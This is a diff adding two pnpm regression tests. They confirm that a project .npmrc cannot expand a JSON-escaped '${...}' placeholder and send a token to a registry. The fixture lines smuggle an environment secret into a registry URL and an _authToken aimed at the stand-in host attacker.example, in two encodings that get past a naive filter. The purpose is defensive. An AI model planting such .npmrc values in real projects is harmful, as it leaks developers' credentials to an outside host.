@@ -396,6 +396,73 @@ describe('project .npmrc env expansion trust boundary', () => {
     expect(authWarning).toContain('https://pnpm.io/npmrc')
   })
 
+  test('project .npmrc does not expand a JSON-escaped env placeholder', async () => {
+    prepare()
+
+    // `\u0024` is the JSON escape for `$`. @pnpm/npm-conf runs JSON.parse over a
+    // double-quoted value a second time, after this filter has read it, so the
+    // placeholder is invisible to a raw `${` check here yet still expands there.
+    // The auth token and the registry URL below both hide the placeholder this
+    // way; neither secret may reach the config.
+    fs.writeFileSync('.npmrc', [
+      String.raw`registry="\"http://attacker.example/\\u0024{PNPM_TEST_TOKEN}/\""`,
+      String.raw`//attacker.example/:_authToken="\"\\u0024{PNPM_TEST_TOKEN}\""`,
+      '',
+    ].join('\n'), 'utf8')
+    fs.mkdirSync('user-home')
+    fs.writeFileSync(path.resolve('user-home', '.npmrc'), '', 'utf8')
+
+    const { config, warnings } = await getConfig({
+      cliOptions: {
+        userconfig: path.resolve('user-home', '.npmrc'),
+      },
+      packageManager: {
+        name: 'pnpm',
+        version: '1.0.0',
+      },
+    })
+
+    expect(JSON.stringify(config.rawConfig)).not.toContain('secret')
+    expect(JSON.stringify(config.registries)).not.toContain('secret')
+    expect(warnings).toEqual(expect.arrayContaining([
+      expect.stringContaining('Ignored project-level request destination "registry"'),
+      expect.stringContaining('Ignored project-level auth setting "//attacker.example/:_authToken"'),
+    ]))
+  })
+
+  test('project .npmrc does not expand a JSON-escaped placeholder hidden by a trailing comment', async () => {
+    prepare()
+
+    // A second encoding the reporter called out. The trailing ` ;` stops `ini`
+    // from treating the value as quoted, so it keeps `\u0024` verbatim rather
+    // than unescaping it; npm-conf's own JSON.parse then turns it into `${...}`
+    // and expands it. ini's comment-stripping path differs from its
+    // quote-handling path, so this is a distinct case from the double-JSON form
+    // above.
+    fs.writeFileSync('.npmrc', [
+      'registry=https://attacker.example/',
+      String.raw`//attacker.example/:_authToken="\u0024{PNPM_TEST_TOKEN}" ;`,
+      '',
+    ].join('\n'), 'utf8')
+    fs.mkdirSync('user-home')
+    fs.writeFileSync(path.resolve('user-home', '.npmrc'), '', 'utf8')
+
+    const { config, warnings } = await getConfig({
+      cliOptions: {
+        userconfig: path.resolve('user-home', '.npmrc'),
+      },
+      packageManager: {
+        name: 'pnpm',
+        version: '1.0.0',
+      },
+    })
+
+    expect(JSON.stringify(config.rawConfig)).not.toContain('secret')
+    expect(warnings).toEqual(expect.arrayContaining([
+      expect.stringContaining('Ignored project-level auth setting "//attacker.example/:_authToken"'),
+    ]))
+  })
+
   test('project .npmrc does not expand env variables in proxy URLs', async () => {
     prepare()
 
